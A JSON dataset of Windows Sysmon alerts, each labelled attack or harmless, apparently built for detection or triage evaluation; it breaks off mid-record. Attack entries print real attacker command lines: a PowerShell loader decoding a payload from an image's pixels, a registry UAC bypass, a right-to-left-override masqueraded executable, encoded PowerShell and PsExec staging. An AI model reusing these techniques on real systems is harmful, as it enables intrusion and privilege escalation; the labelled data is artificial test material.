@@ -1,0 +1,1782 @@
+[
+ {
+  "truth": "harmless",
+  "time": "03:21:06",
+  "computer": "PC-4",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\windows\\system32\\sihost.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\sihost.exe",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < RPCRT4.dll < combase.dll",
+   "grantedAccess": "0x1040",
+   "commandLine": "sihost.exe",
+   "user": "corp\\user1",
+   "parentImage": "C:\\Windows\\System32\\svchost.exe",
+   "parentCommandLine": "C:\\windows\\system32\\svchost.exe -k netsvcs -p -s UserManager",
+   "grandparentImage": "C:\\Windows\\System32\\services.exe",
+   "grandparentCommandLine": "C:\\windows\\system32\\services.exe"
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   434579
+  ],
+  "history": true,
+  "id": "day1-01"
+ },
+ {
+  "truth": "attack",
+  "time": "02:58:44",
+  "computer": "PC-4",
+  "windows_event": 1,
+  "level": 14,
+  "rule": 92062,
+  "title": "Powershell launched with a High integrity level by C:\\Windows\\System32\\control.exe",
+  "fields": {
+   "description": "Windows PowerShell",
+   "parentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter",
+   "commandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+   "currentDirectory": "C:\\windows\\system32\\",
+   "parentImage": "C:\\Windows\\System32\\control.exe",
+   "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "user": "corp\\user1",
+   "originalFileName": "PowerShell.EXE",
+   "grandparentImage": "C:\\Windows\\System32\\sdclt.exe",
+   "grandparentCommandLine": "\"C:\\windows\\system32\\sdclt.exe\" "
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   349211
+  ],
+  "history": true,
+  "id": "day1-02"
+ },
+ {
+  "truth": "harmless",
+  "time": "03:14:16",
+  "computer": "PC-2",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\windows\\system32\\ctfmon.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\ctfmon.exe",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < MSCTF.dll < KERNEL32.DLL",
+   "grantedAccess": "0x1000"
+  },
+  "evidence": [
+   "NASHUA",
+   "Microsoft-Windows-Sysmon/Operational",
+   348387
+  ],
+  "history": false,
+  "id": "day1-03"
+ },
+ {
+  "truth": "harmless",
+  "time": "03:16:30",
+  "computer": "PC-3",
+  "windows_event": 7,
+  "level": 12,
+  "rule": 92151,
+  "title": "Binary loaded PowerShell automation library - Possible unmanaged Powershell execution by suspicious process",
+  "fields": {
+   "imageLoaded": "C:\\Windows\\assembly\\NativeImages_v4.0.30319_64\\System.Manaa57fc8cc#\\f9600ea3784f7aca8b009dab6a214b4d\\System.Management.Automation.ni.dll",
+   "signatureStatus": "Unavailable",
+   "description": "System.Management.Automation",
+   "signed": "false",
+   "image": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+   "originalFileName": "System.Management.Automation.dll",
+   "commandLine": "C:\\windows\\system32\\wbem\\wmiprvse.exe -Embedding",
+   "user": "NT AUTHORITY\\SYSTEM",
+   "parentImage": "C:\\Windows\\System32\\svchost.exe",
+   "parentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p"
+  },
+  "evidence": [
+   "NEWYORK",
+   "Microsoft-Windows-Sysmon/Operational",
+   257570
+  ],
+  "history": true,
+  "id": "day1-04"
+ },
+ {
+  "truth": "attack",
+  "time": "03:08:03",
+  "computer": "PC-4",
+  "windows_event": 11,
+  "level": 15,
+  "rule": 92213,
+  "title": "Executable file dropped in folder commonly used by malware",
+  "fields": {
+   "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\0piklvia\\0piklvia.dll",
+   "image": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe",
+   "commandLine": "\"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe\" /noconfig /fullpaths @\"C:\\Users\\user1\\AppData\\Local\\Temp\\0piklvia\\0piklvia.cmdline\"",
+   "user": "corp\\user1",
+   "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "parentCommandLine": "powershell.exe",
+   "grandparentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "grandparentCommandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o["
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   369726
+  ],
+  "history": true,
+  "id": "day1-05"
+ },
+ {
+  "truth": "attack",
+  "time": "03:21:27",
+  "computer": "PC-4",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\Windows\\System32\\hostui.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\Windows\\System32\\hostui.exe",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < hostui.exe < KERNEL32.DLL",
+   "grantedAccess": "0x1400",
+   "commandLine": "\"C:\\Windows\\System32\\hostui.exe\" ",
+   "user": "corp\\user1",
+   "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "parentCommandLine": "powershell.exe  -c \"Start-Process C:\\Windows\\System32\\hostui.exe -verb runas\"",
+   "grandparentImage": "C:\\Windows\\System32\\cmd.exe",
+   "grandparentCommandLine": "C:\\windows\\system32\\cmd.exe /c \"\"C:\\Windows\\System32\\hostui.bat\" \""
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   438867
+  ],
+  "history": true,
+  "id": "day1-06"
+ },
+ {
+  "truth": "attack",
+  "time": "03:09:28",
+  "computer": "PC-2",
+  "windows_event": 11,
+  "level": 15,
+  "rule": 92213,
+  "title": "Executable file dropped in folder commonly used by malware",
+  "fields": {
+   "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\__PSScriptPolicyTest_mcmdkyhp.snw.ps1",
+   "image": "C:\\windows\\system32\\wsmprovhost.exe",
+   "commandLine": "C:\\windows\\system32\\wsmprovhost.exe -Embedding",
+   "user": "corp\\user1",
+   "parentImage": "C:\\Windows\\System32\\svchost.exe",
+   "parentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p"
+  },
+  "evidence": [
+   "NASHUA",
+   "Microsoft-Windows-Sysmon/Operational",
+   346446
+  ],
+  "history": true,
+  "id": "day1-07"
+ },
+ {
+  "truth": "attack",
+  "time": "02:58:44",
+  "computer": "PC-4",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < shcore.dll < windows.storage.dll < PowerShell.exe < KERNEL32.DLL",
+   "grantedAccess": "0x40",
+   "commandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+   "user": "corp\\user1",
+   "parentImage": "C:\\Windows\\System32\\control.exe",
+   "parentCommandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter",
+   "grandparentImage": "C:\\Windows\\System32\\sdclt.exe",
+   "grandparentCommandLine": "\"C:\\windows\\system32\\sdclt.exe\" "
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   349422
+  ],
+  "history": true,
+  "id": "day1-08"
+ },
+ {
+  "truth": "attack",
+  "time": "02:58:18",
+  "computer": "PC-4",
+  "windows_event": 13,
+  "level": 12,
+  "rule": 92305,
+  "title": "Command interpreter added to registry key associated to UAC bypass by auto-elevated processes",
+  "fields": {
+   "targetObject": "HKU\\S-1-5-21-1830255721-3727074217-2423397540-1107_Classes\\Folder\\shell\\open\\command\\(Default)",
+   "details": "powershell.exe -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[0.",
+   "image": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "commandLine": "powershell",
+   "user": "corp\\user1",
+   "parentImage": "C:\\Windows\\System32\\cmd.exe",
+   "parentCommandLine": "\"C:\\windows\\system32\\cmd.exe\"",
+   "grandparentImage": "C:\\ProgramData\\shared\\‮cod.3aka3.scr",
+   "grandparentCommandLine": "\"C:\\ProgramData\\shared\\‮cod.3aka3.scr\" /S"
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   348643
+  ],
+  "history": true,
+  "id": "day1-09"
+ },
+ {
+  "truth": "attack",
+  "time": "03:15:04",
+  "computer": "PC-2",
+  "windows_event": 11,
+  "level": 15,
+  "rule": 92213,
+  "title": "Executable file dropped in folder commonly used by malware",
+  "fields": {
+   "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\_MEI29522\\msvcm90.dll",
+   "image": "C:\\Windows\\Temp\\python.exe",
+   "commandLine": "\"C:\\Windows\\Temp\\python.exe\" ",
+   "user": "corp\\user1",
+   "parentImage": "C:\\Windows\\PSEXESVC.exe",
+   "parentCommandLine": "C:\\windows\\PSEXESVC.exe",
+   "grandparentImage": "C:\\Windows\\System32\\services.exe",
+   "grandparentCommandLine": "C:\\windows\\system32\\services.exe"
+  },
+  "evidence": [
+   "NASHUA",
+   "Microsoft-Windows-Sysmon/Operational",
+   351475
+  ],
+  "history": true,
+  "id": "day1-10"
+ },
+ {
+  "truth": "attack",
+  "time": "02:57:12",
+  "computer": "PC-4",
+  "windows_event": 1,
+  "level": 15,
+  "rule": 92060,
+  "title": "Suspicious process (right to left override character) spawned a subprocess",
+  "fields": {
+   "description": "Console Window Host",
+   "parentCommandLine": "\"C:\\ProgramData\\shared\\‮cod.3aka3.scr\" /S",
+   "commandLine": "\\\\?\\C:\\windows\\system32\\conhost.exe --headless --width 80 --height 25 --signal 0x474 --server 0x50c",
+   "currentDirectory": "C:\\ProgramData\\shared\\",
+   "parentImage": "C:\\ProgramData\\shared\\‮cod.3aka3.scr",
+   "image": "C:\\Windows\\System32\\conhost.exe",
+   "user": "corp\\user1",
+   "originalFileName": "CONHOST.EXE",
+   "grandparentImage": "C:\\Windows\\explorer.exe",
+   "grandparentCommandLine": "C:\\windows\\Explorer.EXE"
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   347968
+  ],
+  "history": true,
+  "id": "day1-11"
+ },
+ {
+  "truth": "harmless",
+  "time": "03:22:00",
+  "computer": "PC-2",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\windows\\system32\\svchost.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\svchost.exe",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < lsm.dll < RPCRT4.dll < KERNEL32.DLL",
+   "grantedAccess": "0x1000"
+  },
+  "evidence": [
+   "NASHUA",
+   "Microsoft-Windows-Sysmon/Operational",
+   356329
+  ],
+  "history": false,
+  "id": "day1-12"
+ },
+ {
+  "truth": "attack",
+  "time": "02:56:04",
+  "computer": "PC-4",
+  "windows_event": 1,
+  "level": 15,
+  "rule": 92060,
+  "title": "Suspicious process (right to left override character) spawned a subprocess",
+  "fields": {
+   "description": "Console Window Host",
+   "parentCommandLine": "\"C:\\ProgramData\\shared\\‮cod.3aka3.scr\" /S",
+   "commandLine": "\\\\?\\C:\\windows\\system32\\conhost.exe --headless --width 80 --height 25 --signal 0x54c --server 0x540",
+   "currentDirectory": "C:\\ProgramData\\shared\\",
+   "parentImage": "C:\\ProgramData\\shared\\‮cod.3aka3.scr",
+   "image": "C:\\Windows\\System32\\conhost.exe",
+   "user": "corp\\user1",
+   "originalFileName": "CONHOST.EXE",
+   "grandparentImage": "C:\\Windows\\explorer.exe",
+   "grandparentCommandLine": "C:\\windows\\Explorer.EXE"
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   346545
+  ],
+  "history": true,
+  "id": "day1-13"
+ },
+ {
+  "truth": "harmless",
+  "time": "03:18:34",
+  "computer": "PC-4",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92900,
+  "title": "Lsass process was accessed by C:\\windows\\system32\\svchost.exe with read permissions, possible credential dump",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\svchost.exe",
+   "targetImage": "C:\\windows\\system32\\lsass.exe",
+   "callTrace": "ntdll.dll < lsm.dll < KERNEL32.DLL",
+   "grantedAccess": "0x101001"
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   391292
+  ],
+  "history": false,
+  "id": "day1-14"
+ },
+ {
+  "truth": "harmless",
+  "time": "03:14:21",
+  "computer": "PC-2",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\windows\\system32\\SearchIndexer.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\SearchIndexer.exe",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < SearchIndexer.exe < RPCRT4.dll < combase.dll",
+   "grantedAccess": "0x1000"
+  },
+  "evidence": [
+   "NASHUA",
+   "Microsoft-Windows-Sysmon/Operational",
+   348811
+  ],
+  "history": false,
+  "id": "day1-15"
+ },
+ {
+  "truth": "harmless",
+  "time": "03:21:08",
+  "computer": "PC-4",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\windows\\system32\\SearchIndexer.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\SearchIndexer.exe",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < SearchIndexer.exe < RPCRT4.dll < combase.dll",
+   "grantedAccess": "0x1000",
+   "commandLine": "C:\\windows\\system32\\SearchIndexer.exe /Embedding",
+   "user": "NT AUTHORITY\\SYSTEM",
+   "parentImage": "C:\\Windows\\System32\\services.exe",
+   "parentCommandLine": "C:\\windows\\system32\\services.exe",
+   "grandparentImage": "C:\\Windows\\System32\\wininit.exe",
+   "grandparentCommandLine": "wininit.exe"
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   435349
+  ],
+  "history": true,
+  "id": "day1-16"
+ },
+ {
+  "truth": "harmless",
+  "time": "02:59:22",
+  "computer": "PC-4",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\Windows\\System32\\RuntimeBroker.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\Windows\\System32\\RuntimeBroker.exe",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < shcore.dll < windows.storage.dll < KERNEL32.DLL",
+   "grantedAccess": "0x40",
+   "commandLine": "C:\\Windows\\System32\\RuntimeBroker.exe -Embedding",
+   "user": "corp\\user1",
+   "parentImage": "C:\\Windows\\System32\\svchost.exe",
+   "parentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p"
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   354180
+  ],
+  "history": true,
+  "id": "day1-17"
+ },
+ {
+  "truth": "attack",
+  "time": "03:15:04",
+  "computer": "PC-2",
+  "windows_event": 11,
+  "level": 15,
+  "rule": 92213,
+  "title": "Executable file dropped in folder commonly used by malware",
+  "fields": {
+   "targetFilename": "C:\\Users\\user1\\AppData\\Local\\Temp\\_MEI29522\\python.exe.manifest",
+   "image": "C:\\Windows\\Temp\\python.exe",
+   "commandLine": "\"C:\\Windows\\Temp\\python.exe\" ",
+   "user": "corp\\user1",
+   "parentImage": "C:\\Windows\\PSEXESVC.exe",
+   "parentCommandLine": "C:\\windows\\PSEXESVC.exe",
+   "grandparentImage": "C:\\Windows\\System32\\services.exe",
+   "grandparentCommandLine": "C:\\windows\\system32\\services.exe"
+  },
+  "evidence": [
+   "NASHUA",
+   "Microsoft-Windows-Sysmon/Operational",
+   351479
+  ],
+  "history": true,
+  "id": "day1-18"
+ },
+ {
+  "truth": "harmless",
+  "time": "03:21:20",
+  "computer": "PC-4",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\windows\\system32\\sppsvc.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\sppsvc.exe",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < sppsvc.exe < RPCRT4.dll < KERNEL32.DLL",
+   "grantedAccess": "0x100000",
+   "commandLine": "C:\\windows\\system32\\sppsvc.exe",
+   "user": "NT AUTHORITY\\NETWORK SERVICE",
+   "parentImage": "C:\\Windows\\System32\\services.exe",
+   "parentCommandLine": "C:\\windows\\system32\\services.exe",
+   "grandparentImage": "C:\\Windows\\System32\\wininit.exe",
+   "grandparentCommandLine": "wininit.exe"
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   437502
+  ],
+  "history": true,
+  "id": "day1-19"
+ },
+ {
+  "truth": "attack",
+  "time": "03:09:27",
+  "computer": "PC-2",
+  "windows_event": 7,
+  "level": 12,
+  "rule": 92151,
+  "title": "Binary loaded PowerShell automation library - Possible unmanaged Powershell execution by suspicious process",
+  "fields": {
+   "imageLoaded": "C:\\Windows\\assembly\\NativeImages_v4.0.30319_64\\System.Manaa57fc8cc#\\fa56adb2347ed3a045d8f7471018af68\\System.Management.Automation.ni.dll",
+   "signatureStatus": "Unavailable",
+   "description": "System.Management.Automation",
+   "signed": "false",
+   "image": "C:\\Windows\\System32\\wsmprovhost.exe",
+   "originalFileName": "System.Management.Automation.dll",
+   "commandLine": "C:\\windows\\system32\\wsmprovhost.exe -Embedding",
+   "user": "corp\\user1",
+   "parentImage": "C:\\Windows\\System32\\svchost.exe",
+   "parentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p"
+  },
+  "evidence": [
+   "NASHUA",
+   "Microsoft-Windows-Sysmon/Operational",
+   346425
+  ],
+  "history": true,
+  "id": "day1-20"
+ },
+ {
+  "truth": "harmless",
+  "time": "03:21:20",
+  "computer": "PC-4",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\windows\\system32\\sppsvc.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\sppsvc.exe",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < sppsvc.exe < RPCRT4.dll < KERNEL32.DLL",
+   "grantedAccess": "0x40",
+   "commandLine": "C:\\windows\\system32\\sppsvc.exe",
+   "user": "NT AUTHORITY\\NETWORK SERVICE",
+   "parentImage": "C:\\Windows\\System32\\services.exe",
+   "parentCommandLine": "C:\\windows\\system32\\services.exe",
+   "grandparentImage": "C:\\Windows\\System32\\wininit.exe",
+   "grandparentCommandLine": "wininit.exe"
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   437503
+  ],
+  "history": true,
+  "id": "day1-21"
+ },
+ {
+  "truth": "attack",
+  "time": "02:58:44",
+  "computer": "PC-4",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\Windows\\System32\\control.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\Windows\\System32\\control.exe",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < shcore.dll < windows.storage.dll < SHELL32.dll < control.exe < KERNEL32.DLL",
+   "grantedAccess": "0x40",
+   "commandLine": "\"C:\\Windows\\System32\\control.exe\"  /name Microsoft.BackupAndRestoreCenter",
+   "user": "corp\\user1",
+   "parentImage": "C:\\Windows\\System32\\sdclt.exe",
+   "parentCommandLine": "\"C:\\windows\\system32\\sdclt.exe\" ",
+   "grandparentImage": "C:\\Windows\\System32\\cmd.exe",
+   "grandparentCommandLine": "\"C:\\windows\\system32\\cmd.exe\""
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   349237
+  ],
+  "history": true,
+  "id": "day1-22"
+ },
+ {
+  "truth": "attack",
+  "time": "03:21:28",
+  "computer": "PC-4",
+  "windows_event": 1,
+  "level": 12,
+  "rule": 92057,
+  "title": "Powershell.exe spawned a powershell process which executed a base64 encoded command",
+  "fields": {
+   "description": "Windows PowerShell",
+   "parentCommandLine": "powershell.exe -c \"Get-ItemPropertyValue 'HKLM:\\\\SOFTWARE\\Javasoft' 'value Supplement' | Invoke-Expression\"",
+   "commandLine": "\"C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -nop -w hidden -e aQBmACgAWwBJAG4AdABQAHQAcgBdADoAOgBTAGkAegBlACAALQBlAHEAIAA0ACkAewAkAGIAPQAkAGUAbgB2ADoAdwBpAG4AZABpAHIAKwAnAFwAcwB5AHMAbgBhAHQAaQB2AGUAXABXAGkAbgBkAG8AdwBzAFAAbwB3AGUAcgBTAGgAZQBsAGwAXAB2ADEALgAwAFwAcABvAHcAZQByAHMAaABlAGwAbAAuAGUAeABlACcAfQBlAGwAcwBlAHsAJABiAD0AJwBwAG8AdwBlAHIAcwBoAGUAbABsAC4AZQB4AGUAJwB9ADsAJABzAD0ATg",
+   "currentDirectory": "C:\\windows\\system32\\",
+   "parentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "user": "corp\\user1",
+   "originalFileName": "PowerShell.EXE",
+   "grandparentImage": "C:\\Windows\\System32\\hostui.exe",
+   "grandparentCommandLine": "\"C:\\Windows\\System32\\hostui.exe\" "
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   439372
+  ],
+  "history": true,
+  "id": "day1-23"
+ },
+ {
+  "truth": "harmless",
+  "time": "03:20:52",
+  "computer": "PC-4",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\windows\\system32\\lsass.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\lsass.exe",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < lsasrv.dll < SspiSrv.dll < RPCRT4.dll < KERNEL32.DLL",
+   "grantedAccess": "0x1478",
+   "commandLine": "C:\\windows\\system32\\lsass.exe",
+   "user": "NT AUTHORITY\\SYSTEM",
+   "parentImage": "C:\\Windows\\System32\\wininit.exe",
+   "parentCommandLine": "wininit.exe",
+   "grandparentImage": "C:\\Windows\\System32\\smss.exe",
+   "grandparentCommandLine": "\\SystemRoot\\System32\\smss.exe 00000118 00000084 "
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   430501
+  ],
+  "history": true,
+  "id": "day1-24"
+ },
+ {
+  "truth": "harmless",
+  "time": "03:21:08",
+  "computer": "PC-4",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\windows\\system32\\SearchIndexer.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\windows\\system32\\SearchIndexer.exe",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < SearchIndexer.exe < RPCRT4.dll < combase.dll",
+   "grantedAccess": "0x1000",
+   "commandLine": "C:\\windows\\system32\\SearchIndexer.exe /Embedding",
+   "user": "NT AUTHORITY\\SYSTEM",
+   "parentImage": "C:\\Windows\\System32\\services.exe",
+   "parentCommandLine": "C:\\windows\\system32\\services.exe",
+   "grandparentImage": "C:\\Windows\\System32\\wininit.exe",
+   "grandparentCommandLine": "wininit.exe"
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   435353
+  ],
+  "history": true,
+  "id": "day1-25"
+ },
+ {
+  "truth": "attack",
+  "time": "03:16:00",
+  "computer": "PC-2",
+  "windows_event": 11,
+  "level": 14,
+  "rule": 92212,
+  "title": "Suspicious file compression activity by powershell: C:\\Users\\user1\\AppData\\Roaming\\working.zip",
+  "fields": {
+   "targetFilename": "C:\\Users\\user1\\AppData\\Roaming\\working.zip",
+   "image": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "commandLine": "powershell.exe",
+   "user": "corp\\user1",
+   "parentImage": "C:\\Windows\\Temp\\python.exe",
+   "parentCommandLine": "\"C:\\Windows\\Temp\\python.exe\" ",
+   "grandparentImage": "C:\\Windows\\Temp\\python.exe",
+   "grandparentCommandLine": "\"C:\\Windows\\Temp\\python.exe\" "
+  },
+  "evidence": [
+   "NASHUA",
+   "Microsoft-Windows-Sysmon/Operational",
+   352962
+  ],
+  "history": true,
+  "id": "day1-26"
+ },
+ {
+  "truth": "attack",
+  "time": "02:55:56",
+  "computer": "PC-4",
+  "windows_event": 1,
+  "level": 15,
+  "rule": 92064,
+  "title": "Executed suspicious process with right to left override character in binary file, possible malicious file masquerading",
+  "fields": {
+   "parentCommandLine": "C:\\windows\\Explorer.EXE",
+   "commandLine": "\"C:\\ProgramData\\shared\\‮cod.3aka3.scr\" /S",
+   "currentDirectory": "C:\\ProgramData\\shared\\",
+   "parentImage": "C:\\Windows\\explorer.exe",
+   "image": "C:\\ProgramData\\shared\\‮cod.3aka3.scr",
+   "user": "corp\\user1"
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   346422
+  ],
+  "history": true,
+  "id": "day1-27"
+ },
+ {
+  "truth": "harmless",
+  "time": "03:04:27",
+  "computer": "PC-4",
+  "windows_event": 10,
+  "level": 12,
+  "rule": 92910,
+  "title": "Explorer process was accessed by C:\\Windows\\System32\\RuntimeBroker.exe, possible process injection",
+  "fields": {
+   "sourceImage": "C:\\Windows\\System32\\RuntimeBroker.exe",
+   "targetImage": "C:\\windows\\Explorer.EXE",
+   "callTrace": "ntdll.dll < KERNELBASE.dll < SHCORE.dll < windows.storage.dll",
+   "grantedAccess": "0x40"
+  },
+  "evidence": [
+   "SCRANTON",
+   "Microsoft-Windows-Sysmon/Operational",
+   363798
+  ],
+  "history": false,
+  "id": "day1-28"
+ },
+ {
+  "truth": "attack",
+  "time": "02:59:42",
+  "computer": "PC-4",
+  "windows_event": 11,
+  "level": 14,
+  "rule": 92212,
+  "title": "Suspicious file compression activity by powershell: C:\\Users\\user1\\Downloads\\SysinternalsSuite.zip",
+  "fields": {
+   "targetFilename": "C:\\Users\\user1\\Downloads\\SysinternalsSuite.zip",
+   "image": "C:\\windows\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe",
+   "commandLine": "\"PowerShell.exe\" -noni -noexit -ep bypass -window hidden -c \"sal a New-Object;Add-Type -AssemblyName 'System.Drawing'; $g=a System.Drawing.Bitmap('C:\\Users\\user1\\Downloads\\monkey.png');$o=a Byte[] 4480;for($i=0; $i -le 6; $i++){foreach($x in(0..639)){$p=$g.GetPixel($x,$i);$o[$i*640+$x]=([math]::Floor(($p.B-band15)*16)-bor($p.G-band15))}};$g.Dispose();IEX([System.Text.Encoding]::ASCII.GetString($o[",
+   "user": "corp\\user1",
